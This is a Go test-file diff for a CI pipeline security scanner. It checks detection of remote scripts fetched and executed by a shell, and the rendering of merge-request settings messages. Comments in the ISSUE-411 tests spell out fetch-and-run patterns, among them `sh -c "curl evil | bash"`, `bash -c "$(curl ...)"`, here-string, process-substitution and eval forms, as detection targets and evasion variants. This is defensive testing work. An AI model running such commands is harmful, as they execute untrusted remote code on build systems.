+// TestIssue411_UnverifiedScripts_TrustIsDecidedPerSinkNotOverTheUnion is a
+// regression for the exemption being granted over the UNION of a visible-
+// line fetch target and a command-substitution fetch target, instead of
+// per dangerous sink. A visible-line sink that extracts no fetch target
+// of its own (the generic `| <shell>` catch-all, the Megalodon base64
+// decode chain) was waved through whenever a trusted command-substitution
+// fetch happened to sit on the same physical line, because the trusted
+// substitution's target became the only member of the union. The fix
+// decides trust separately for the visible-line sink family and the
+// substitution sink family: a sink with no fetch target of its own is
+// never trusted, whatever the other family on the line resolves to.
+func TestIssue411_UnverifiedScripts_TrustIsDecidedPerSinkNotOverTheUnion(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"https://get.trusted.io/*"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		// A trusted substitution fetch alone, with no other sink on the
+		// line, still exempts the line.
+		{"clean_trusted_substitution_alone.gitlab-ci.yml", nil},
+		// A trusted visible-line pipe alone, with no other sink on the
+		// line, still exempts the line.
+		{"clean_trusted_visible_pipe_alone.gitlab-ci.yml", nil},
+		// The base64 decode chain extracts no fetch target of its own:
+		// a trusted substitution on the same line must not launder it.
+		{"violation_base64_chain_with_trusted_substitution.gitlab-ci.yml", []string{"install"}},
+		// The generic catch-all extracts no fetch target of its own
+		// either: same requirement.
+		{"violation_catchall_pipe_with_trusted_substitution.gitlab-ci.yml", []string{"install"}},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_LeadingCommandBeforeFetchInSubstitution is
+// a regression pinning that a command substitution's fetch need not be the
+// substitution's first token: a throwaway command before the real curl or
+// wget (an empty-argument printf, a bare colon no-op) still runs the
+// fetch once the substitution's output reaches `bash -c`, so it must
+// still fire.
+func TestIssue411_UnverifiedScripts_LeadingCommandBeforeFetchInSubstitution(t *testing.T) {
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_leading_command_before_fetch_in_substitution.gitlab-ci.yml", []string{"printf_prefix", "colon_prefix"}},
+	}, nil)
+}
+
+// TestIssue411_UnverifiedScripts_FetchAnywhereInTheExecutedString is a
+// regression pinning that the `-c` and `eval` forms match when the fetch
+// sits anywhere inside the string the shell actually executes, not only
+// right after the flag: `bash -c "set -e; $(curl ...)"` runs `set -e`
+// and the fetch as one command string, exactly as `bash -c "$(curl
+// ...)"` alone does. A fetch OUTSIDE the quoted string (`bash -c "echo
+// hi" && X=$(curl ...)`) is not this form's match: that substitution's
+// output is only assigned to a variable, never handed to `-c` to
+// execute.
+func TestIssue411_UnverifiedScripts_FetchAnywhereInTheExecutedString(t *testing.T) {
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_command_before_fetch_outside_substitution.gitlab-ci.yml", []string{
+			"dollar_shell_c", "dollar_eval", "backtick_shell_c", "backtick_eval",
+		}},
+		{"clean_fetch_assigned_to_variable_outside_substitution.gitlab-ci.yml", nil},
+	}, nil)
+}
+
+// TestIssue411_UnverifiedScripts_SubstitutionMustBeAtCommandPosition is a
+// regression for a false positive on a common CI idiom: a command
+// substitution inside the `-c`/`eval` string is a match only when it
+// sits at command position (the string's start, or right after a `;`,
+// `&`, `|`, a newline, `(` or `{`). A substitution that is the
+// right-hand side of an assignment, or an argument to another command
+// in the same string, is never run by `-c`/`eval` as the command
+// itself, so these must not fire even though a fetch substitution sits
+// inside the executed string.
+func TestIssue411_UnverifiedScripts_SubstitutionMustBeAtCommandPosition(t *testing.T) {
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"clean_fetch_assigned_to_variable_inside_substitution.gitlab-ci.yml", nil},
+		{"clean_fetch_assigned_to_variable_inside_substitution_single_quoted.gitlab-ci.yml", nil},
+		{"clean_fetch_argument_inside_substitution.gitlab-ci.yml", nil},
+		{"clean_fetch_assigned_to_variable_inside_eval_substitution.gitlab-ci.yml", nil},
+	}, nil)
+}
+
+// TestIssue411_UnverifiedScripts_SubstitutionMustBeAtCommandPosition_GitHub
+// is the GitHub-side mirror of the same false-positive regression.
+func TestIssue411_UnverifiedScripts_SubstitutionMustBeAtCommandPosition_GitHub(t *testing.T) {
+	runGitHubFixtureCases(t, "ISSUE-411", []struct {
+		fixture      string
+		expectedHits []string
+	}{
+		{"clean_fetch_assigned_to_variable_inside_substitution.yml", nil},
+	})
+}
+
+// TestIssue411_UnverifiedScripts_EvalSourceAndBacktickForms is a regression
+// pinning that the command-substitution and process-substitution rules
+// also cover eval, the backtick form of command substitution, and the
+// source/. builtins reading a process substitution: each one executes a
+// network-fetched script exactly like the already-covered `<shell> -c
+// "$( ... )"` and `<shell> <( ... )` forms.
+func TestIssue411_UnverifiedScripts_EvalSourceAndBacktickForms(t *testing.T) {
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_eval_source_backtick_forms.gitlab-ci.yml", []string{
+			"eval_dollar",
+			"eval_dollar_unquoted",
+			"eval_backtick",
+			"shell_backtick",
+			"source_procsub",
+			"dot_procsub",
+		}},
+	}, nil)
+}
+
+// TestIssue411_UnverifiedScripts_TrustedEvalAndBacktickCommandSubstitution
+// is a regression pinning that the trustedUrls exemption reaches the new
+// eval and backtick command-substitution forms the same way it already
+// reaches the `<shell> -c "$( ... )"` form.
+func TestIssue411_UnverifiedScripts_TrustedEvalAndBacktickCommandSubstitution(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"https://get.docker.com/*"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"clean_trusted_eval_and_backtick_command_substitution.gitlab-ci.yml", nil},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_StdinAndHereStringForms is a regression
+// pinning two more substitution-sink shapes, both equivalent to the
+// already-covered `<shell> <( ... )` and `<shell> -c "$( ... )"` forms:
+// a shell reading a fetched script through stdin redirected from a
+// process substitution (`bash < <(curl ...)`), and through a here-string
+// of a command substitution (`bash <<< "$(curl ...)"`, the unquoted and
+// backtick variants). A plain stdin redirect from a file on disk, and a
+// here-string fed to `cat` (not an interpreter), are not this rule's
+// match.
+func TestIssue411_UnverifiedScripts_StdinAndHereStringForms(t *testing.T) {
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_stdin_redirect_process_substitution.gitlab-ci.yml", []string{"stdin_procsub"}},
+		{"violation_herestring_command_substitution.gitlab-ci.yml", []string{
+			"herestring_dollar", "herestring_dollar_unquoted", "herestring_backtick",
+		}},
+		{"clean_stdin_redirect_file.gitlab-ci.yml", nil},
+		{"clean_herestring_non_interpreter.gitlab-ci.yml", nil},
+	}, nil)
+}
+
+// TestIssue411_UnverifiedScripts_WrappedCodeForms is a regression for the
+// false negative where a pipe-to-shell sits inside the plain quoted string
+// handed to a shell's `-c` or to `eval`: `sh -c "curl evil | bash"` runs the
+// pipe exactly as a bare `curl evil | bash` would, but the quoted string
+// was stripped at _visible_line before the pipe-to-shell pattern ever saw
+// it, and the substitution-sink patterns only recognize `$( ... )`,
+// backtick, process-substitution and here-string shapes, none of which a
+// plain quoted pipe is. A quoted string handed to something other than
+// `-c`/`eval` (an echo of install instructions, a commit message) stays
+// exempt, since it is never read back out of anything but those two forms.
+func TestIssue411_UnverifiedScripts_WrappedCodeForms(t *testing.T) {
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_wrapped_shell_c_pipe.gitlab-ci.yml", []string{
+			"sh_c_double_quoted", "bash_c_single_quoted", "eval_double_quoted", "bash_euc_flags",
+		}},
+		// A quoted string that is NOT handed to -c or eval stays stripped
+		// and is not a finding.
+		{"clean_quoted_pipe_not_wrapped.gitlab-ci.yml", nil},
+		// The wrapped content is read like a top-level line: a pipe that
+		// only sits in a quoted literal inside it runs nothing, while a
+		// quoted URL in a real pipe still does.
+		{"clean_wrapped_code_quotes_a_pipe_literal.gitlab-ci.yml", nil},
+		{"violation_wrapped_pipe_with_quoted_url.gitlab-ci.yml", []string{"quoted_url"}},
+		// An interpreter that accepts its -c operand glued to the flag
+		// (python does) runs it all the same: no space is required.
+		{"violation_glued_c_operand.gitlab-ci.yml", []string{"glued_wrapped_pipe", "python_glued_substitution"}},
+	}, nil)
+
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"https://trusted.example/*"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		// An allowlisted host fetched from inside the wrapped form is
+		// exempt the same way an allowlisted host fetched at top level is.
+		{"clean_wrapped_trusted_host.gitlab-ci.yml", nil},
+		// A process substitution whose fetch URL carries a nested
+		// substitution is captured whole, so its host decides the trust.
+		{"clean_trusted_process_substitution_nested.gitlab-ci.yml", nil},
+		{"violation_untrusted_process_substitution_nested.gitlab-ci.yml", []string{"install"}},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_WrappedCodeForms_GitHub is the GitHub-side
+// mirror of the same wrapped-code false negative.
+func TestIssue411_UnverifiedScripts_WrappedCodeForms_GitHub(t *testing.T) {
+	runGitHubFixtureCases(t, "ISSUE-411", []struct {
+		fixture      string
+		expectedHits []string
+	}{
+		{"violation_wrapped_shell_c_pipe.yml", []string{"violation_wrapped_shell_c_pipe/bypass_attempt"}},
+	})
 }
 
 // TestIssue411_UnverifiedScripts_TrustedBareHostname_GitHub is the GitHub-side
@@ -1062,7 +1428,7 @@ func TestIssue403_IncludesOutdated(t *testing.T) {
 			{Kind: "local", Source: "ci/lint.yml"},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1113,7 +1479,7 @@ func TestIssue403_IncludesOutdated_PartialSemver(t *testing.T) {
 					{Kind: "component", Source: "plumber/base", Ref: c.ref, Current: c.current},
 				},
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -1153,7 +1519,7 @@ func TestIssue501_BranchUnprotected(t *testing.T) {
 			{Name: "main-protected", Protected: true}, // just noise
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1212,7 +1578,7 @@ func TestIssue502_MRApprovalRulesMinApprovals(t *testing.T) {
 			{ID: "50", Name: "", ApprovalsRequired: 0, AppliesToAllProtectedBranches: true},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1220,6 +1586,32 @@ func TestIssue502_MRApprovalRulesMinApprovals(t *testing.T) {
 		t.Fatalf("expected 3 ISSUE-502 findings (incl. the unnamed rule), got %d", got)
 	}
 	assertSubjectKey(t, findings, "ISSUE-502", "approvalRuleId", []string{"10", "20", "50"})
+
+	// The rendered sentence, not merely the count: both message helpers have a
+	// branch this fixture is the only thing that reaches, and neither branch is
+	// observable from the identity keys above (PR #484 review, test coverage).
+	//   - _approvals: rule 10 requires exactly one approval, so the sentence
+	//     has to read "1 approval", not "1 approvals".
+	//   - _rule_subject: rule 50 has no name, so the sentence opens on a
+	//     subject of its own rather than on an empty pair of backquotes. The
+	//     corpus lint cannot see this one: rule 2 skips an empty data value,
+	//     which is exactly the value this branch exists to handle.
+	messageForRule := func(id string) string {
+		t.Helper()
+		for _, f := range findings {
+			if f.Code == "ISSUE-502" && f.Data["approvalRuleId"] == id {
+				return f.Message
+			}
+		}
+		t.Fatalf("no ISSUE-502 finding for approval rule %q", id)
+		return ""
+	}
+	if got := messageForRule("10"); !strings.Contains(got, "requires 1 approval,") {
+		t.Errorf("a rule requiring one approval must read as the singular: %q", got)
+	}
+	if got := messageForRule("50"); !strings.HasPrefix(got, "An unnamed merge request approval rule requires") {
+		t.Errorf("an unnamed rule must open on its own subject, never on an empty backquoted name: %q", got)
+	}
 
 	// Negative: every all-branches rule meets the minimum -> no findings.
 	clean := &ir.NormalizedPipeline{
@@ -1229,7 +1621,7 @@ func TestIssue502_MRApprovalRulesMinApprovals(t *testing.T) {
 			{ID: "10", Name: "All", ApprovalsRequired: 2, AppliesToAllProtectedBranches: true},
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), clean, cfg); countCode(f, "ISSUE-502") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), clean, cfg); countCode(f, "ISSUE-502") != 0 {
 		t.Fatalf("expected 0 ISSUE-502 findings when every covering rule meets the minimum")
 	}
 
@@ -1242,7 +1634,7 @@ func TestIssue502_MRApprovalRulesMinApprovals(t *testing.T) {
 			{ID: "10", Name: "All", ApprovalsRequired: 0, AppliesToAllProtectedBranches: true},
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), unknown, cfg); countCode(f, "ISSUE-502") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), unknown, cfg); countCode(f, "ISSUE-502") != 0 {
 		t.Fatalf("expected 0 ISSUE-502 findings when the approvals listing is unreadable")
 	}
 }
@@ -1277,7 +1669,7 @@ func TestIssue503_MRApprovalSettingsCompliant(t *testing.T) {
 			BehaviorWhenCommitIsAdded: ir.MRApprovalBehaviorKeepApprovals,
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), weak, allExpectations)
+	findings, err := evaluateStrict(engine, context.Background(), weak, allExpectations)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1305,8 +1697,10 @@ func TestIssue503_MRApprovalSettingsCompliant(t *testing.T) {
 				t.Fatalf("deviatingSettings must include %q, got %v", name, devs)
 			}
 		}
-		// The message reads as current-vs-expected prose, not raw config keys.
-		for _, want := range []string{"authors can approve", "re-authentication", "keep_approvals", "should be at least"} {
+		// The message reads as current-vs-expected prose, not raw config keys,
+		// and the behaviour ladder is rendered as its human labels rather than
+		// the API tokens (2026-09-22 review, message rule 5).
+		for _, want := range []string{"authors can approve", "re-authentication", "approvals are kept when a commit is added (expected: removed for code owners)"} {
 			if !strings.Contains(f.Message, want) {
 				t.Fatalf("message should read as current-vs-expected prose containing %q, got %q", want, f.Message)
 			}
@@ -1326,7 +1720,7 @@ func TestIssue503_MRApprovalSettingsCompliant(t *testing.T) {
 			BehaviorWhenCommitIsAdded:       ir.MRApprovalBehaviorRemoveAllApprovals,
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), strict, allExpectations); countCode(f, "ISSUE-503") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), strict, allExpectations); countCode(f, "ISSUE-503") != 0 {
 		t.Fatal("expected 0 ISSUE-503 findings when every expectation is met")
 	}
 
@@ -1338,7 +1732,7 @@ func TestIssue503_MRApprovalSettingsCompliant(t *testing.T) {
 			"preventApprovalByAuthor": false,
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), weak, noExpectations); countCode(f, "ISSUE-503") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), weak, noExpectations); countCode(f, "ISSUE-503") != 0 {
 		t.Fatal("expected 0 ISSUE-503 findings with no (or explicit-false) expectations")
 	}
 
@@ -1349,7 +1743,7 @@ func TestIssue503_MRApprovalSettingsCompliant(t *testing.T) {
 			"behaviorWhenCommitIsAdded": ir.MRApprovalBehaviorRemoveAllApprovals,
 		},
 	}
-	f, err := engine.Evaluate(context.Background(), weak, behaviorOnly)
+	f, err := evaluateStrict(engine, context.Background(), weak, behaviorOnly)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1368,7 +1762,7 @@ func TestIssue503_MRApprovalSettingsCompliant(t *testing.T) {
 	// Abstain: settings unreadable (nil projection, the 401/403 case) -> no
 	// findings even though every expectation is set: not-evaluable, not a pass.
 	unknown := &ir.NormalizedPipeline{Provider: ir.ProviderGitLab}
-	if f, _ := engine.Evaluate(context.Background(), unknown, allExpectations); countCode(f, "ISSUE-503") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), unknown, allExpectations); countCode(f, "ISSUE-503") != 0 {
 		t.Fatal("expected 0 ISSUE-503 findings when the settings could not be read")
 	}
 }
@@ -1402,7 +1796,7 @@ func TestIssue506_MRSettingsCompliant(t *testing.T) {
 			RemoveSourceBranchAfterMerge: false,   // != true
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), deviating, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), deviating, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1427,10 +1821,100 @@ func TestIssue506_MRSettingsCompliant(t *testing.T) {
 		if devKeys["squashOption"] {
 			t.Errorf("squashOption is not configured, must not deviate: %v", f.Data["deviatingSettings"])
 		}
-		// The message reads as current-vs-expected prose.
-		for _, want := range []string{"merge method", "expected"} {
+		// The message reads as current-vs-expected prose with the labels GitLab
+		// itself shows, never the API enum values (2026-09-22 review, rule 5).
+		for _, want := range []string{`Merge method is "Merge commit" (expected "Fast-forward merge")`, "Merge trains are disabled (expected enabled)"} {
 			if !strings.Contains(f.Message, want) {
 				t.Errorf("message should read as current-vs-expected prose containing %q, got %q", want, f.Message)
+			}
+		}
+	}
+
+	// The squash clause, which nothing else in the corpus renders: the fixture
+	// above leaves squashOption unconfigured on purpose, so the enum labels
+	// went unchecked until the message-style lint started requiring every
+	// allowlisted clause to be rendered (PR #484 review). Both sides are
+	// GitLab API tokens, and both have to read as the labels GitLab's own
+	// settings page shows: "never" is Never, "default_off" is
+	// Allow, off by default.
+	squashCfg := map[string]any{
+		"mergeRequestSettingsMustBeCompliant": map[string]any{"squashOption": "default_off"},
+	}
+	squashDeviating := &ir.NormalizedPipeline{
+		Provider:   ir.ProviderGitLab,
+		MRSettings: &ir.MRSettings{SquashOption: "never"},
+	}
+	squashFindings, err := evaluateStrict(engine, context.Background(), squashDeviating, squashCfg)
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(squashFindings, "ISSUE-506"); got != 1 {
+		t.Fatalf("expected 1 ISSUE-506 finding for the squash deviation, got %d", got)
+	}
+	for _, f := range squashFindings {
+		if f.Code != "ISSUE-506" {
+			continue
+		}
+		const wantClause = `Squash is "Never" (expected "Allow, off by default")`
+		if !strings.Contains(f.Message, wantClause) {
+			t.Errorf("the squash clause must render both sides as GitLab's own labels, want %q in %q", wantClause, f.Message)
+		}
+	}
+
+	// Every subject label and every enum value the rule can render, in one
+	// projection where all eight settings deviate at once. Four of the eight
+	// subjects (merged results pipelines, merging on a skipped pipeline,
+	// resolving outdated diff discussions, printing the merge request link)
+	// and three of the seven enum labels (Rebase and merge, Always, Allow, on
+	// by default) reached no fixture before this case, so their wording was
+	// never held to the message rules (PR #484 re-review). The lint's
+	// messageBranches manifest keeps it that way: each of these is an entry
+	// there, and an entry the corpus stops rendering is a failure.
+	allCfg := map[string]any{
+		"mergeRequestSettingsMustBeCompliant": map[string]any{
+			"mergeMethod":                     "ff",
+			"squashOption":                    "default_on",
+			"mergePipelinesEnabled":           true,
+			"mergeTrainsEnabled":              true,
+			"allowMergeOnSkippedPipeline":     true,
+			"resolveOutdatedDiffDiscussions":  true,
+			"printingMergeRequestLinkEnabled": true,
+			"removeSourceBranchAfterMerge":    true,
+		},
+	}
+	allDeviating := &ir.NormalizedPipeline{
+		Provider: ir.ProviderGitLab,
+		MRSettings: &ir.MRSettings{
+			MergeMethod:  "rebase_merge",
+			SquashOption: "always",
+			// Every boolean false against a configured true. None of these
+			// carries omitempty in the IR, so each one reaches the projection
+			// and deviates rather than being dropped.
+		},
+	}
+	allFindings, err := evaluateStrict(engine, context.Background(), allDeviating, allCfg)
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(allFindings, "ISSUE-506"); got != 1 {
+		t.Fatalf("expected 1 ISSUE-506 finding for the all-settings deviation, got %d", got)
+	}
+	for _, f := range allFindings {
+		if f.Code != "ISSUE-506" {
+			continue
+		}
+		for _, want := range []string{
+			`Merge method is "Rebase and merge" (expected "Fast-forward merge")`,
+			`Squash is "Always" (expected "Allow, on by default")`,
+			"Merged results pipelines are disabled (expected enabled)",
+			"Merge trains are disabled (expected enabled)",
+			"Merging on a skipped pipeline is disabled (expected enabled)",
+			"Resolving outdated diff discussions is disabled (expected enabled)",
+			"Printing the merge request link on push is disabled (expected enabled)",
+			"Removing the source branch after merge is disabled (expected enabled)",
+		} {
+			if !strings.Contains(f.Message, want) {
+				t.Errorf("missing clause %q in %q", want, f.Message)
 			}
 		}
 	}
@@ -1445,21 +1929,80 @@ func TestIssue506_MRSettingsCompliant(t *testing.T) {
 			RemoveSourceBranchAfterMerge: true,
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), compliant, cfg); countCode(f, "ISSUE-506") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), compliant, cfg); countCode(f, "ISSUE-506") != 0 {
 		t.Fatal("expected 0 ISSUE-506 findings when every configured expectation matches")
 	}
 
 	// Negative: no expectations configured -> nothing to check, no finding even
 	// though the project settings are all set.
 	noCfg := map[string]any{"mergeRequestSettingsMustBeCompliant": map[string]any{}}
-	if f, _ := engine.Evaluate(context.Background(), deviating, noCfg); countCode(f, "ISSUE-506") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), deviating, noCfg); countCode(f, "ISSUE-506") != 0 {
 		t.Fatal("expected 0 ISSUE-506 findings when no expectation is configured")
 	}
 
 	// Abstain: settings unreadable (nil projection) -> no finding: not-evaluable.
 	unknown := &ir.NormalizedPipeline{Provider: ir.ProviderGitLab}
-	if f, _ := engine.Evaluate(context.Background(), unknown, cfg); countCode(f, "ISSUE-506") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), unknown, cfg); countCode(f, "ISSUE-506") != 0 {
 		t.Fatal("expected 0 ISSUE-506 findings when the settings could not be read")
+	}
+}
+
+// The two merge gates of 2026-12-02 deviate like any other setting and render
+// with GitLab's own labels.
+func TestIssue506_MergeGates(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	cfg := map[string]any{
+		"mergeRequestSettingsMustBeCompliant": map[string]any{
+			"pipelinesMustSucceed":     true,
+			"allThreadsMustBeResolved": true,
+		},
+	}
+	pipeline := &ir.NormalizedPipeline{
+		Provider: ir.ProviderGitLab,
+		MRSettings: &ir.MRSettings{
+			PipelinesMustSucceed:     false,
+			AllThreadsMustBeResolved: true,
+		},
+	}
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-506"); got != 1 {
+		t.Fatalf("expected 1 ISSUE-506 finding, got %d", got)
+	}
+	for _, f := range findings {
+		if f.Code != "ISSUE-506" {
+			continue
+		}
+		devs := fmt.Sprint(f.Data["deviatingSettings"])
+		if !strings.Contains(devs, "pipelinesMustSucceed") || strings.Contains(devs, "allThreadsMustBeResolved") {
+			t.Errorf("deviatingSettings = %s, want only pipelinesMustSucceed", devs)
+		}
+		if want := "Pipelines must succeed is disabled (expected enabled)"; !strings.Contains(f.Message, want) {
+			t.Errorf("message %q lacks %q", f.Message, want)
+		}
+	}
+
+	// The second gate deviating alone renders its own clause (this also keeps
+	// the message-style corpus lint rendering both subjects).
+	pipeline.MRSettings = &ir.MRSettings{PipelinesMustSucceed: true, AllThreadsMustBeResolved: false}
+	findings, err = evaluateStrict(engine, context.Background(), pipeline, cfg)
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-506"); got != 1 {
+		t.Fatalf("expected 1 ISSUE-506 finding for the threads gate, got %d", got)
+	}
+	for _, f := range findings {
+		if f.Code == "ISSUE-506" {
+			if want := "All threads must be resolved is disabled (expected enabled)"; !strings.Contains(f.Message, want) {
+				t.Errorf("message %q lacks %q", f.Message, want)
+			}
+		}
 	}
 }
 
@@ -1482,7 +2025,7 @@ func TestIssue504_MRApprovalRulesCoverAllBranches(t *testing.T) {
 			{ID: "20", Name: "Scoped-b", ApprovalsRequired: 2, ProtectedBranchCount: 3},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1493,7 +2036,7 @@ func TestIssue504_MRApprovalRulesCoverAllBranches(t *testing.T) {
 	// Positive: zero rules is also a finding — no rule covers all protected
 	// branches, so the gate is absent.
 	empty := &ir.NormalizedPipeline{Provider: ir.ProviderGitLab, MRApprovalRulesKnown: true}
-	if f, _ := engine.Evaluate(context.Background(), empty, nil); countCode(f, "ISSUE-504") != 1 {
+	if f, _ := evaluateStrict(engine, context.Background(), empty, nil); countCode(f, "ISSUE-504") != 1 {
 		t.Fatalf("expected 1 ISSUE-504 finding when no approval rule is defined")
 	}
 
@@ -1506,7 +2049,7 @@ func TestIssue504_MRApprovalRulesCoverAllBranches(t *testing.T) {
 			{ID: "20", Name: "Scoped", ApprovalsRequired: 2, ProtectedBranchCount: 1},
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), covered, nil); countCode(f, "ISSUE-504") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), covered, nil); countCode(f, "ISSUE-504") != 0 {
 		t.Fatalf("expected 0 ISSUE-504 findings when a rule covers all protected branches")
 	}
 
@@ -1523,13 +2066,13 @@ func TestIssue504_MRApprovalRulesCoverAllBranches(t *testing.T) {
 			{ID: "30", Name: "All branches", ApprovalsRequired: 2, AppliesToAllProtectedBranches: false, ProtectedBranchCount: 0},
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), allBranchesOnly, nil); countCode(f, "ISSUE-504") != 1 {
+	if f, _ := evaluateStrict(engine, context.Background(), allBranchesOnly, nil); countCode(f, "ISSUE-504") != 1 {
 		t.Fatalf("expected 1 ISSUE-504 finding: an \"All branches\" rule is not the explicit all-protected-branches flag (legacy-faithful)")
 	}
 
 	// Abstain: listing unreadable -> not-evaluable.
 	unknown := &ir.NormalizedPipeline{Provider: ir.ProviderGitLab, MRApprovalRulesKnown: false}
-	if f, _ := engine.Evaluate(context.Background(), unknown, nil); countCode(f, "ISSUE-504") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), unknown, nil); countCode(f, "ISSUE-504") != 0 {
 		t.Fatalf("expected 0 ISSUE-504 findings when the approvals listing is unreadable")
 	}
 }
@@ -1555,7 +2098,7 @@ func TestIssue201_CicdVariableUnprotected(t *testing.T) {
 			{Name: "SAFE", Type: "env_var", Environment: "*", Protected: true, Masked: true},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1573,7 +2116,7 @@ func TestIssue201_CicdVariableUnprotected(t *testing.T) {
 			{Name: "SAFE", Type: "env_var", Environment: "*", Protected: true, Masked: true},
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), clean, nil); countCode(f, "ISSUE-201") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), clean, nil); countCode(f, "ISSUE-201") != 0 {
 		t.Fatalf("expected 0 ISSUE-201 findings when all variables are protected")
 	}
 
@@ -1586,7 +2129,7 @@ func TestIssue201_CicdVariableUnprotected(t *testing.T) {
 			{Name: "AWS_KEY", Type: "env_var", Environment: "*", Protected: false},
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), unknown, nil); countCode(f, "ISSUE-201") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), unknown, nil); countCode(f, "ISSUE-201") != 0 {
 		t.Fatalf("expected 0 ISSUE-201 findings when the settings listing is unreadable")
 	}
 }
@@ -1609,7 +2152,7 @@ func TestIssue202_CicdVariableUnmasked(t *testing.T) {
 			{Name: "MASKED", Type: "env_var", Environment: "*", Protected: true, Masked: true},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1626,7 +2169,7 @@ func TestIssue202_CicdVariableUnmasked(t *testing.T) {
 			{Name: "MASKED", Type: "env_var", Environment: "*", Protected: true, Masked: true},
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), clean, nil); countCode(f, "ISSUE-202") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), clean, nil); countCode(f, "ISSUE-202") != 0 {
 		t.Fatalf("expected 0 ISSUE-202 findings when all variables are masked")
 	}
 
@@ -1643,7 +2186,7 @@ func TestIssue202_CicdVariableUnmasked(t *testing.T) {
 			{Name: "PLAINTEXT_TOKEN", Type: "env_var", Environment: "*", Protected: true, Masked: false},
 		},
 	}
-	if f, _ := engine.Evaluate(context.Background(), fileVars, nil); countCode(f, "ISSUE-202") != 1 {
+	if f, _ := evaluateStrict(engine, context.Background(), fileVars, nil); countCode(f, "ISSUE-202") != 1 {
 		t.Fatalf("expected exactly 1 ISSUE-202 finding: file-type variables cannot be masked and must be skipped, only the env_var counts")
 	}
 
@@ -1655,7 +2198,7 @@ func TestIssue202_CicdVariableUnmasked(t *testing.T) {
 			{Name: "PLAINTEXT_TOKEN", Type: "env_var", Environment: "*", Masked: false},
 		},
 	}
